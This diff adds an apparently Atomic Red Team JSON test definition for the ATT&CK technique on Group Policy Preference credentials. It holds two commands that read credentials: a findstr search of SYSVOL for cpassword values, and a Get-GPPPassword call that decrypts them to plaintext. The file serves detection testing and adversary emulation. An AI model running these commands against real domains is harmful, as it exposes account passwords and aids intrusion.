@@ -1,0 +1,19 @@
+{
+  "ID": "T1552.006",
+  "Title": "Unsecured Credentials: Group Policy Preferences",
+  "Description": "This technique covers locating and retrieving credentials stored in encrypted cpassword values within Group Policy Preference XML files on domain-joined systems, which can then be decrypted to recover plaintext passwords.",
+  "atomic_tests": [
+    {
+      "title": "GPP Passwords (findstr)",
+      "auto_generated_guid": "870fe8fb-5e23-4f5f-b89d-dd7fe26f3b5f",
+      "description": "Searches SYSVOL XML files on the domain controller for the cpassword string used in Group Policy Preferences.",
+      "command": "findstr /S cpassword %logonserver%\\sysvol\\*.xml\n"
+    },
+    {
+      "title": "GPP Passwords (Get-GPPPassword)",
+      "auto_generated_guid": "e9584f82-322c-474a-b831-940fd8b4455c",
+      "description": "Uses the Get-GPPPassword PowerShell script to find and decrypt cpassword values in Group Policy Preference files.",
+      "command": ". \"#{gpp_script_path}\"\nGet-GPPPassword -Verbose\n"
+    }
+  ]
+}
